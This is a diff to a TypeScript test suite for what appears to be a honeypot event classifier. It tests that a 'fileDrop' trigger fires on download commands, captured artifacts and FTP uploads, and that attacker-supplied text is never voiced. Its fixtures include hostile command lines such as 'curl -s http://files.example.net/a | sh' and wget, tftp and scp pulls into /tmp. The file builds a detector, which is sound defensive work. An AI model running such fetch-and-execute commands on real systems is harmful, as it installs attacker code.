@@ -58,15 +58,22 @@ describe("classifyVoice", () => {
     }
   })
 
-  it("flags file drops: download commands now, a dropped-file field later", () => {
+  it("flags file drops: download commands, URLs, captured files and FTP uploads", () => {
     for (const cmd of ["wget http://files.example.net/x.sh", "curl -O http://files.example.net/x", "cd /tmp && busybox wget http://files.example.net/a", "tftp -g -r x 192.0.2.9", "scp user@192.0.2.9:x .", "sh -c 'curl -s http://files.example.net/a | sh'", "sudo wget http://files.example.net/a"]) {
       expect(triggers(live({ Command: cmd })), cmd).toContain("fileDrop")
     }
     for (const cmd of ["cat wget.log", "echo curl", "ls /usr/bin/scp"]) {
       expect(triggers(live({ Command: cmd })), cmd).not.toContain("fileDrop")
     }
-    expect(triggers(live({}, undefined, { DroppedFileSha256: "ab".repeat(32) }))).toEqual(["fileDrop"])
-    expect(triggers(live({}, undefined, { DroppedFileSha256: "" }))).toEqual([])
+    expect(triggers(live({ Artifact: { SHA256: "ab".repeat(32) } }))).toEqual(["fileDrop"])
+    expect(triggers(live({ Artifact: { SHA256: "" } }))).toEqual([])
+    expect(triggers(live({ ArtifactURLs: ["http://192.0.2.1/a"] }))).toEqual(["fileDrop"])
+    expect(triggers(live({ ArtifactURLs: [] }))).toEqual([])
+    const stor = { Protocol: "FTP", Kind: "FTP", Command: "STOR /incoming/x" }
+    expect(triggers(live(stor))).toEqual(["fileDrop"])
+    // Captured: the artifact event raises it, so the command doesn't count twice.
+    expect(triggers(live({ ...stor, Metadata: { ftp_upload_captured: "true" } }))).toEqual([])
+    expect(triggers(live({ ...stor, Protocol: "SSH" }))).toEqual([])
     expect(triggers(live({}, undefined, { SomethingElse: "x" }))).toEqual([])
   })
 
@@ -96,12 +103,12 @@ describe("voice templating", () => {
   it("never speaks attacker-controlled text", () => {
     const evil = (s: string): LiveEvent => ({
       event: {
-        ...evilEvent({ Command: `sudo ${s}`, User: s, Password: s, SourceIp: s, Description: s, RequestURI: s, UserAgent: s }),
+        ...evilEvent({ Command: `sudo ${s}`, User: s, Password: s, SourceIp: s, Description: s, RequestURI: s, UserAgent: s, Artifact: { SHA256: s, MimeType: s }, ArtifactURLs: [s] }),
         Status: "Start",
         Kind: s, // not a known kind
       },
       geo: { country: s, countryName: s, asn: s },
-      extra: { DroppedFile: s },
+      extra: { NewField: s },
     })
     for (const s of [...PAYLOADS, BINARY, "Germany", "root", "203.0.113.9", "Mallory says hello"]) {
       const e = evil(s)
